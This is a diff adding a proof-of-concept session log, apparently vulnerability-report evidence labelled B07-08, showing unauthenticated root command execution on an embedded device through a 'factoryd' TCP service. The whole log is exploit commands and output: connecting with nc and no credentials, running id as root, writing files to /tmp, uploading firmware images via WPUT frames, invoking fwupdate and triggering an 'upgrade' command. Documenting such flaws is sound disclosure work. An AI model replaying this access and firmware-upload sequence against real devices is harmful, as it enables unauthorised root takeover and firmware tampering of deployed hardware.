@@ -1,0 +1,44 @@
+$ nc 127.0.0.1 59763        # connection 1; no credentials are ever sent
+>>> id
+<<< uid=0(admin) gid=0(root)
+<<< $END
+>>> cat /usr/lib/version
+<<< PTMP.MA-1.v7.55-1.47069
+<<< $END
+>>> echo "shell=$$ parent=$PPID exe=$(readlink /proc/$PPID/exe) stat=$(cut -d" " -f1-4 /proc/$PPI...
+<<< shell=828 parent=823 exe=/usr/sbin/utilbox stat=823 (factoryd) S 179
+<<< $END
+>>> echo "written via unauthenticated factoryd TCP/7777 (B07-08 PoC)" > /tmp/B07-08_poc.txt
+<<< $END
+>>> cat /tmp/B07-08_poc.txt
+<<< written via unauthenticated factoryd TCP/7777 (B07-08 PoC)
+<<< $END
+>>> ls -la /tmp/ | grep -i fwupdate; echo rc=$?
+<<< rc=1
+<<< $END
+>>> WPUT frame (A): name=/tmp/fwupdate.bin size=2040 md5=0cd9ff6ded88a05e9c22d74aeed72cb0
+<<< $END
+>>> ls -l /tmp/fwupdate.bin; md5sum /tmp/fwupdate.bin
+<<< -rw-------    1 admin    root          2040 Dec 28 22:08 /tmp/fwupdate.bin
+<<< 0cd9ff6ded88a05e9c22d74aeed72cb0  /tmp/fwupdate.bin
+<<< $END
+>>> /usr/sbin/fwupdate 2>&1
+<<< fwupdate: Unsupported image format
+<<< $END
+>>> ls -la /tmp/ | grep -i fwupdate
+<<< -rw-------    1 admin    root          2040 Dec 28 22:08 .fwupdate.bin
+<<< $END
+>>> rm -f /tmp/.fwupdate.bin
+<<< $END
+>>> WPUT frame (B): name=/tmp/fwupdate.bin size=2040 md5=9729c3d52f52c105efcfaec64c447f5e
+<<< $END
+>>> ls -l /tmp/fwupdate.bin; md5sum /tmp/fwupdate.bin
+<<< -rw-------    1 admin    root          2040 Dec 28 22:08 /tmp/fwupdate.bin
+<<< 9729c3d52f52c105efcfaec64c447f5e  /tmp/fwupdate.bin
+<<< $END
+>>> echo done > /tmp/B07-08_done
+<<< $END
+$ nc 127.0.0.1 59763        # connection 2; no credentials are ever sent
+>>> WCMD frame: 'upgrade' (framed built-in command)
+<<< $END
+<<< recv() after $END: EOF (session handler exited)
